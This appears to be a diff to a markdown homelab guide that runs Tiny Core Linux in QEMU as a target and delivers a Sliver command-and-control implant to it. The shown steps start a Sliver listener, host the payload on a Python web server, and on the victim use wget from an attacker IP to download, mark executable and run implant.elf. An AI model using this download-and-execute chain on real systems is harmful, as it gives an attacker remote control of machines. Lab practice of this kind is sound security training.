@@ -14,8 +14,8 @@
   
 ### Step 3: Run Tiny Core Linux in Qemu
 Launch command prompt:
-- cd to folder holding Qemu files
-- qemu-system-x86_64.exe -boot d -cdrom <file path of Tiny Core Linux ISO> -m 1024
+`cd to folder holding Qemu files`  
+`qemu-system-x86_64.exe -boot d -cdrom <file path of Tiny Core Linux ISO> -m 1024`  
 
 <img width="554" height="86" alt="image" src="https://github.com/user-attachments/assets/542388d8-05b9-4c0e-a2e0-c13e57929dc9" />
   
@@ -30,7 +30,6 @@ Launch sliver on attacker machine > start http listener > generate http payload:
 <img width="396" height="54" alt="image" src="https://github.com/user-attachments/assets/2facc3fe-77c4-4130-b9d2-ac1ca46850cc" />
 
   
-  
 ### Step 5: Start python web server on attacker machine to host Sliver payload
 On attacker machine, start python web server:  
 `cd to Sliver folder`  
@@ -42,3 +41,5 @@ On Tiny Core Linux in Qemu:
 `wget http://<attacker IP>:8080/implant.elf`
 `chmod +x implant.elf`  
 `./implant.elf`
+  
+<img width="421" height="67" alt="image" src="https://github.com/user-attachments/assets/d2069ce0-e620-4352-949e-da01b6e1fc6e" />
